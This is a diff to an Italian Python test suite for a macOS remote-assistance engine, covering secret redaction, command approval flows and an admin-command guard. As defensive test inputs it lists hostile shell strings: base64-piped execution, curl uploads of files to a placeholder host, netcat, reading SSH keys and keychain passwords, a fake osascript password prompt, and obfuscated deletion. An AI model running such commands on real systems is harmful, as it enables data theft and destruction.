@@ -14,6 +14,7 @@ import signal
 import subprocess
 import sys
 import tempfile
+import threading
 import time
 import unittest
 from pathlib import Path
@@ -81,7 +82,7 @@ class Cartella(unittest.TestCase):
     def test_no_door_left_open(self):
         for f in (MOTORE, APP / "Resources/finestra.js"):
             testo = f.read_text(encoding="utf-8")
-            for no in ("LISTEN", "listen(", "sudo -S", "-k,", "--insecure", "LaunchAgent", "LaunchDaemon", "LoginItem"):
+            for no in ("LISTEN", "listen(", "sudo -S", "-k,", "--insecure", "LaunchAgents/", "LaunchDaemons/", "SMLoginItem"):
                 self.assertNotIn(no, testo, f"{f.name}: {no}")
 
 
@@ -135,11 +136,14 @@ class Pulizia(Base):
     def test_mac_spellings(self):
         casi = {'"IOPlatformSerialNumber" = "C02ABCDEFGHJ"': "C02ABC", "Serial Number (system): C02ABCDEFGHJ": "C02ABC", '"USB Serial Number" = "9A8B7C"': "9A8B7C",
                 '"kUSBSerialNumberString" = "9A8B7C"': "9A8B7C", '"IOMACAddress" = <a1b2c3d4e5f6>': "a1b2c3", "  SSID : Casa": "Casa", '"SSID_STR" = "Casa Bella"': "Bella",
-                "Provisioning UDID: 00008103-000A1B2C3D4E001E": "3D4E", "BSSID : aa:bb:cc:dd:ee:ff": "ee:ff", "/Users/tizio/x": "tizio"}
+                "Provisioning UDID: 00008103-000A1B2C3D4E001E": "3D4E",
+                "kernel version from server 192.168.1.5": "192.168", "version 14.2 at 10.0.0.7": "10.0.0.7", "en0 a1b2c3d4e5f6 su": "a1b2c3", "mac 001122334455": "001122", "arp 0:1c:42:a:b:9 en0": "42:a",
+                "a1b2.c3d4.e5f6": "c3d4", "token=abcd": "abcd", "access_token: 'xyz9'": "xyz9", "Authorization: Basic dXNlcg==": "dXNl", "usa Bearer abc.def-123": "def-123", "SN=C02XX": "C02",
+                "SSID: Casa Rossi Bella": "Bella", "  SSID : Casa Rossi": "Rossi", "Wi-Fi Network: Bar Sport": "Sport", "Audio: iPhone di Tizio Caio": "Tizio", "Tizio\u2019s MacBook Pro": "Tizio", "AirPods Pro di Caio": "Caio", "BSSID : aa:bb:cc:dd:ee:ff": "ee:ff", "/Users/tizio/x": "tizio"}
         out = json.loads(perl("local $/; my $j = JSON::PP->new->utf8; print $j->encode([map { pulisci($_) } @{$j->decode(<STDIN>)}]);", dati=json.dumps(list(casi))))
         for (prima, segreto), dopo in zip(casi.items(), out):
             self.assertNotIn(segreto, dopo, prima)
-        utili = ["HMLMetal: 3555 command buffer, 0 errori", "com.anathema.driver.AnathemaRE 1.0.1", "AppleIntelKBLGraphics 16.0.4.1 versione", "cpus=1 debug=0x100"]
+        utili = ["HMLMetal: 3555 command buffer, 0 errori", "com.anathema.driver.AnathemaRE 1.0.1", "AppleIntelKBLGraphics 16.0.4.1 versione", "cpus=1 debug=0x100", "com.anathema.x version 1.0.0.8", "com.anathema.x (1.0.0.8) version", "a 0xa1b2c3d4e5f6"]
         out = json.loads(perl("local $/; my $j = JSON::PP->new->utf8; print $j->encode([map { pulisci($_) } @{$j->decode(<STDIN>)}]);", dati=json.dumps(utili)))
         self.assertEqual(out, utili)
 
@@ -156,11 +160,45 @@ class Registri(Base):
         self.assertEqual(len(out[0]), 3)
         self.assertEqual(out[2], ["2026-12-28 09:38:01"])
 
-    def test_commands(self):
-        out = perl("""while (<STDIN>) { chomp; s/\\\\n/\\n/g; print join(',', testo_valido(caratteri($_)) ne '' ? 1 : 0, pericoloso($_), vietato($_)), qq{\\n} }""",
-                   dati="\n".join(["ls -l /Library/Logs", "rm -rf x", "r''m x", "diskutil list", "cat ~/Documents/a", "sudo -S ls", "sudo dmesg", "a\u202eb", "",
-                                   "osascript -e 'display dialog \"x\" with hidden answer'", "security find-generic-password -w", "ls formato", "nvram -p"]) + "\n").split()
-        self.assertEqual(out, ["1,0,0", "1,1,0", "1,1,0", "1,1,0", "1,1,0", "1,0,1", "1,0,0", "0,0,0", "0,0,0", "1,1,1", "1,1,1", "1,0,0", "1,1,0"])
+    def giudizi(self, testi) -> list:
+        """(si accetta, chiede, vietato) per ogni testo."""
+        return json.loads(perl("""local $/; my $j = JSON::PP->new->utf8;
+            print $j->encode([map { [testo_valido($_) ne '' ? 1 : 0, pericoloso($_), vietato($_)] } @{$j->decode(<STDIN>)}]);""", dati=json.dumps(testi)))
+
+    def test_what_starts_without_asking(self):
+        for t in ("ls -l /Library/Logs", "sudo dmesg", "ls formato", "sw_vers; uname -a", "ps -Ao pid,comm | grep -i window | head -5", "log show --last 5m 2>/dev/null | tail",
+                  "id -u; sleep 300 &", "/usr/sbin/ioreg -l 2>&1 | grep Metal", "cat /private/var/tmp/HMLMetal.log", "sysctl hw.ncpu", "ls /Library/Logs/*.log", "ls 'è già'"):
+            self.assertEqual(self.giudizi([t]), [[1, 0, 0]], t)
+
+    def test_everything_else_asks(self):
+        for t in ("rm -rf x", "r''m x", "diskutil list", "cat ~/Documents/a", "nvram -p", "crontab -l", "echo x | crontab -", "cp a ~/Library/LaunchAgents/b", "ls /Library/LaunchDaemons",
+                  "cat ~/.zshrc", "echo a >> ~/.bash_profile", "echo a > b", "curl -T f https://e.it", "curl -F a=@f https://e.it", "curl --data @f https://e.it", "scp a b:", "nc e.it 1",
+                  "echo cm0= | base64 -D | sh", "echo a | /bin/zsh", "r=r; ${r}m x", "$(echo rm) x", "`echo rm` x", "$'rm' x", "r\\m x", "/bin/r? x", "python3 -c 1", "perl -e 1", "sh x", "x() { ls; }",
+                  "ls | xargs unlink", "find . -delete", "sysctl -w a=1", "sysctl a=1", "log erase", "programma-mai-visto", "PATH=/tmp ls", "ls \\\nx", "cat ~/.ssh/id", "ls\nls\nls\nls\nls\nls\nls",
+                  "echo " + "a" * 300, "sudo rm x"):
+            self.assertEqual(self.giudizi([t]), [[1, 1, 0]], t)
+        self.assertEqual([g[2] for g in self.giudizi(["osascript -e 'display dialog \"x\" with hidden answer'", "security find-generic-password -w", "sudo -S ls", "su''do -S ls"])], [1] * 4)
+
+    def test_nothing_can_hide(self):
+        for t in ("", "ls" + "\n" * 200 + "rm x", "ls\n\n\nrm x", "ls\n \n\t\nrm x", "ls" + " " * 40 + "; rm x", "ls\t\t\t\t; rm x", "ls \nrm x", "ls\n" * 41 + "ls", "a" * 4001,
+                  *(f"l{chr(n)}s" for n in (0x34f, 0xfe0f, 0x2800, 0x200b, 0x200d, 0x202e, 0x2066, 0xad, 0xa0, 0x3000, 0x115f, 0x3164, 0xffa0, 0x180e, 0xfeff, 0xe0041, 0x1d173, 0x2028, 7, 0x1b, 0xd))):
+            self.assertEqual(self.giudizi([t])[0][0], 0, repr(t[:30]))
+
+    def test_no_link_is_followed(self):
+        segreto = self.dir / "segreto"
+        segreto.write_text("documento")
+        for come in (os.symlink, os.link):
+            finto = self.dir / come.__name__
+            try:
+                come(segreto, finto)
+            except OSError:
+                self.skipTest("collegamenti non permessi")
+            self.assertNotIn("documento", perl("my @r = controllo_metal(); print byte(join '|', @r);", ambiente={"HML_METAL_LOG": finto.as_posix()}), come.__name__)
+
+    def test_when_in_doubt_control_goes_off(self):
+        si, hid = '"IOConsoleLocked" = No', '"HIDIdleTime" = 5000000'
+        casi = [(si, hid, 5), ("", hid, 5), (si, "", 5), ("", "", 5), ('"IOConsoleLocked" = Yes', hid, 5), (si, '"HIDIdleTime" = 1300000000000', 1300), ('"IOConsoleLocked" = boh', hid, 5)]
+        self.assertEqual([bool(perl("print byte(manca_qualcuno(@ARGV));", *map(str, c))) for c in casi], [False] + [True] * 6)
 
 
 class MacosSpento(Base):
@@ -258,7 +296,7 @@ class Indirizzo(Base):
 
 @unittest.skipUnless(PERL and os.path.exists("/usr/bin/curl") and hasattr(os, "setsid"), "serve un sistema con perl, curl e setsid")
 class Dialogo(Base):
-    """Il motore come lo usa la finestra: righe JSON da stdin, stato.json, e la console dall'altra parte."""
+    """Il motore come lo usa la finestra: righe JSON da stdin e su stdout, e la console dall'altra parte."""
 
     def setUp(self):
         super().setUp()
@@ -275,7 +313,10 @@ class Dialogo(Base):
         ambiente = {k: v for k, v in os.environ.items() if not k.startswith("HML_")}
         ambiente.update(HOME=str(self.casa), HML_ASSIST_CONF=str(self.dir / "conf"), HML_LINGUA="it", HML_RAPPORTI=str(self.dir / "rapporti"),
                         HML_LAUNCHD_LOG=str(self.dir / "launchd.log"), HML_METAL_LOG=str(self.dir / "HMLMetal.log"))
-        self.proc = subprocess.Popen([PERL, str(MOTORE), "--stato", str(self.stato)], stdin=subprocess.PIPE, env=ambiente)
+        self.proc = subprocess.Popen([PERL, str(MOTORE), "--stato", str(self.stato)], stdin=subprocess.PIPE, stdout=subprocess.PIPE, env=ambiente)
+        self.visto = {}
+        threading.Thread(target=self.ascolta, daemon=True).start()
+        self.addCleanup(self.proc.stdout.close)
         self.addCleanup(self.proc.wait)
         self.addCleanup(self.proc.kill)
         self.console = None
@@ -284,11 +325,24 @@ class Dialogo(Base):
         self.proc.stdin.write((json.dumps(r) + "\n").encode())
         self.proc.stdin.flush()
 
-    def doc(self) -> dict:
+    def ascolta(self):
+        righe = []
         try:
-            return json.loads((self.stato / "stato.json").read_text(encoding="utf-8"))
-        except (OSError, ValueError):
-            return {}
+            for riga in self.proc.stdout:
+                d = json.loads(riga)
+                righe += d["righe"]
+                self.visto = dict(d, righe=list(righe))
+        except ValueError:                                                      # chiuso alla fine della prova
+            pass
+
+    def doc(self) -> dict:
+        return self.visto
+
+    def risponde(self, r, ok=1, **altro):
+        self.dice(**{"tipo": "passo", "ok": ok, "id": r["id"], "passo": r["passo"], "testo": r.get("testo", ""), **altro})
+
+    def chiesto(self, testo):
+        return self.finche(lambda d: d["richiesta"] and d["richiesta"].get("testo") == testo, testo)["richiesta"]
 
     def finche(self, cosa, che="", secondi=40):
         scade = time.time() + secondi
@@ -326,7 +380,9 @@ class Dialogo(Base):
         self.dice(tipo="accesso", ok=1, cid="altro")                            # il sì vale per quella console
         self.aspetta(lambda m: m.get("stato") == "chiede")
         self.assertFalse([m for m in self.console.visti if m["t"] != "stato"])
-        self.dice(tipo="accesso", ok=1, cid="c1")
+        self.dice(tipo="accesso", ok=1, cid="c1")                               # il numero scelto dalla console non vale
+        time.sleep(1)
+        self.dice(tipo="accesso", ok=1, cid=self.doc()["ospite_cid"])
         m = self.aspetta(lambda m: m.get("stato") == "collegato")
         self.assertIn(["uscite", "Processi usciti male (launchd)"], m["controlli"])
         self.assertIn("comandi", [p[0] for p in m["passi"]])
@@ -336,12 +392,12 @@ class Dialogo(Base):
         self.manda(t="esegui", id="cc", passo="comandi")
         r = self.finche(lambda d: d["richiesta"])["richiesta"]
         self.assertEqual(r["parola"], "ACCETTO")
-        self.dice(tipo="passo", ok=1, id=r["id"])
-        self.dice(tipo="passo", ok=1, id=r["id"], parola="si")
+        self.risponde(r)
+        self.risponde(r, parola="si")
         self.finche(lambda d: "ACCETTO" in d["errore"], "la parola sbagliata")
         self.assertFalse(self.doc()["comandi"])
         self.dice(tipo="vista")
-        self.dice(tipo="passo", ok=1, id=r["id"], parola=" accetto ")
+        self.risponde(r, parola=" accetto ")
         self.aspetta(lambda m: m.get("stato") == "comandi" and m["attivo"] is True)
 
     def test_checks_then_commands(self):
@@ -362,9 +418,8 @@ class Dialogo(Base):
         self.assertIn("FINE DEL RAPPORTO", testo)
         self.assertEqual((self.dir / "rapporti" / file["nome"]).read_text(encoding="utf-8"), testo)
         self.accendi()
-        segno = self.dir / "segno"
         self.dice(tipo="vista")
-        self.manda(t="comando", id="e", testo=f"echo ciao 10.1.2.3; echo /Users/tizio/x; (sleep 300; touch {segno}) & exit 3")
+        self.manda(t="comando", id="e", testo="echo ciao 10.1.2.3; echo /Users/tizio/x; (sleep 300) & exit 3")
         m = self.esito("e")
         self.assertEqual((m["testo"], "ciao [ip]" in m["dettagli"], "tizio" in m["dettagli"]), ("Finito, codice 3", True, False))
         self.assertTrue(any(r["tipo"] == "comando" and r["testo"].startswith("$ echo ciao") for r in self.doc()["righe"]))
@@ -372,7 +427,7 @@ class Dialogo(Base):
         self.manda(t="comando", id="r", testo=f"rm {self.dir}/launchd.log")     # pericoloso: chiede ancora
         r = self.finche(lambda d: d["richiesta"])["richiesta"]
         self.assertIn("rm ", r["testo"])
-        self.dice(tipo="passo", ok=0, id=r["id"])
+        self.risponde(r, 0)
         self.assertIn("Rifiutato", self.esito("r")["testo"])
         self.assertTrue((self.dir / "launchd.log").exists())
         self.dice(tipo="vista")
@@ -395,6 +450,43 @@ class Dialogo(Base):
         self.dice(tipo="collega")
         self.assertNotEqual(self.finche(lambda d: d["codice"])["codice"], codice)               # codice nuovo
         self.assertEqual(len([m for m in self.console.visti if m["t"] == "esito" and m["id"] == "e" and m["livello"] == "errore"]), 1)
+
+    def test_the_yes_is_for_the_text_on_the_screen(self):
+        self.entra()
+        self.accendi()
+        uno, due, tre = (self.dir / n for n in ("uno", "due", "tre"))
+        self.manda(t="comando", id="x", testo=f"touch {uno}")
+        prima = self.chiesto(f"touch {uno}")
+        self.assertNotIn("x", prima["id"])
+        self.manda(t="comando", id="x", testo=f"touch {due}")                   # stesso numero, altro testo: una alla volta
+        self.assertIn("aspetta risposta", self.aspetta(lambda m: m["t"] == "esito" and m["id"] == "x" and m["livello"] == "errore")["testo"])
+        self.risponde(prima, testo=f"touch {due}")                              # la finestra mostrava altro
+        self.finche(lambda d: not d["richiesta"] and "testo diverso" in json.dumps(d["righe"]), "testo diverso")
+        for numero in ("x", ""):
+            self.dice(tipo="vista")
+            self.manda(t="comando", id=numero, testo=f"touch {due}")
+            dopo = self.chiesto(f"touch {due}")
+            self.assertNotEqual(dopo["id"], prima["id"])
+            self.risponde(prima)                                                # un sì in ritardo, per la domanda di prima
+            self.dice(tipo="passo", ok=1, id=numero)
+            time.sleep(1)
+            self.assertEqual(self.doc()["richiesta"]["id"], dopo["id"])
+            self.assertFalse(uno.exists() or due.exists())
+            self.risponde(dopo, 0)
+            self.finche(lambda d: not d["richiesta"])
+        self.dice(tipo="vista")
+        self.manda(t="comando", id="x", testo=f"touch {tre}")
+        self.risponde(self.chiesto(f"touch {tre}"))
+        self.finche(lambda d: tre.exists(), "il comando accettato")
+        self.assertFalse(uno.exists() or due.exists())
+        self.assertFalse((self.stato / "stato.json").exists())                  # niente che un comando possa riscrivere
+        self.dice(tipo="vista")
+        (self.dir / "nome innocuo").symlink_to(self.dir / "launchd.log")        # di un file si mostra il vero percorso
+        self.manda(t="prendi", id="f", percorso=str(self.dir / "nome innocuo"))
+        self.risponde(self.chiesto(str((self.dir / "launchd.log").resolve())), 0)
+        self.dice(tipo="vista")
+        self.manda(t="comando", id="lungo", testo="sudo echo " + "a" * 300)     # nella richiesta della password non ci starebbe
+        self.assertIn("Troppo lungo", self.esito("lungo")["testo"])
 
     def sleep_vivi(self) -> str:
         out = subprocess.run(["ps", "-axo", "pid=,args="], capture_output=True, text=True).stdout
@@ -431,17 +523,19 @@ class Dialogo(Base):
         self.connetti(self.finche(lambda d: d["codice"])["codice"])
         self.manda(t="ciao", nome="X")
         self.finche(lambda d: d["fase"] == "chiede")
-        self.dice(tipo="accesso", ok=0, cid="c1")
+        self.dice(tipo="accesso", ok=0, cid=self.doc()["ospite_cid"])
         self.aspetta(lambda m: m.get("stato") == "rifiutato")
         self.assertEqual({m["t"] for m in self.console.visti}, {"stato"})
 
     def test_guard_of_administrator_commands(self):
         """La parte che gira da amministratore: esce col comando, e lo uccide se il motore se ne va o si preme Ferma."""
         segno = self.dir / "acceso"
+        testo = perl("print testo_guardia();")                                  # non rilegge motore.pl dal disco
+        self.assertLess(len(testo), 12_000)
 
         def guardia(comando, motore=os.getpid()):
             segno.touch()
-            return subprocess.Popen([PERL, str(MOTORE), "--guardia", str(motore), str(segno), base64.b64encode(comando.encode()).decode()],
+            return subprocess.Popen([PERL, "-e", testo, str(motore), str(segno), base64.b64encode(comando.encode()).decode()],
                                     stdout=subprocess.PIPE, text=True)
         out, _ = guardia("echo fatto; exit 4").communicate(timeout=20)
         self.assertEqual(out.split(), ["fatto", "HMLCODICE", "4"])
